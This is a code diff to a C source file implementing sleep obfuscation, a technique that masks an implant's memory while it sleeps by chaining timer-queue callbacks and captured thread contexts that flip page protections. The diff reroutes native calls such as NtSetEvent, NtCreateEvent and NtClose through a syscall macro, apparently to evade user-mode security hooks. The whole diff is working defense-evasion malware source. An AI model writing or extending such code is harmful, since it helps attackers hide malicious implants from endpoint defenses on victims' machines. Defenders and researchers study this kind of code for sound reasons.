@@ -1,6 +1,7 @@
 #include "SleepObf.h"
 #include "Globals.h"
 #include "Memory.h"
+#include "Syscalls.h"
 
 static BYTE g_KeyBytes[16] = {
     0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55,
@@ -11,7 +12,7 @@ static USTRING g_Key = { 16, 16, g_KeyBytes };
 /** @brief Timer 回调函数：触发指定内核事件以同步上下文捕获或唤醒主线程 */
 static VOID NTAPI EventSet(PVOID Parameter, BOOLEAN TimerOrWaitFired) {
     (VOID)TimerOrWaitFired;
-    API.NtSetEvent(Parameter, NULL);
+    CHARON_NT(NtSetEvent)(Parameter, NULL);
 }
 
 /**
@@ -41,8 +42,8 @@ VOID SleepObf(DWORD time) {
     HANDLE EvtAwake    = NULL;
 
     if (NT_SUCCESS(API.RtlCreateTimerQueue(&hTimerQueue))) {
-        if (NT_SUCCESS(API.NtCreateEvent(&EvtWait, 0x1F0003, NULL, NotificationEvent, FALSE)) &&
-            NT_SUCCESS(API.NtCreateEvent(&EvtAwake, 0x1F0003, NULL, NotificationEvent, FALSE))) {
+        if (NT_SUCCESS(CHARON_NT(NtCreateEvent)(&EvtWait, 0x1F0003, NULL, NotificationEvent, FALSE)) &&
+            NT_SUCCESS(CHARON_NT(NtCreateEvent)(&EvtAwake, 0x1F0003, NULL, NotificationEvent, FALSE))) {
             HANDLE hTimer[8] = { 0 };
             if (NT_SUCCESS(API.RtlCreateTimer(hTimerQueue, &hTimer[0], (WAITORTIMERCALLBACK)(PVOID)API.RtlCaptureContext, &OriginCtx, 0, 0, 0x00000020))) {
                 API.RtlCreateTimer(hTimerQueue, &hTimer[1], EventSet, EvtWait, 50, 0, 0x0000000C);
@@ -88,7 +89,7 @@ VOID SleepObf(DWORD time) {
                 ProtRX.R8  = PAGE_EXECUTE_READ;
                 ProtRX.R9  = (DWORD64)&ProtVal;
 
-                Awaking.Rip = (DWORD64)API.NtSetEvent;
+                Awaking.Rip = (DWORD64)CHARON_NT(NtSetEvent);
                 Awaking.Rcx = (DWORD64)EvtAwake;
                 Awaking.Rdx = 0;
 
@@ -104,11 +105,11 @@ VOID SleepObf(DWORD time) {
             }
 
             if (EvtWait) {
-                API.NtClose(EvtWait);
+                CHARON_NT(NtClose)(EvtWait);
                 EvtWait = NULL;
             }
             if (EvtAwake) {
-                API.NtClose(EvtAwake);
+                CHARON_NT(NtClose)(EvtAwake);
                 EvtAwake = NULL;
             }
         }
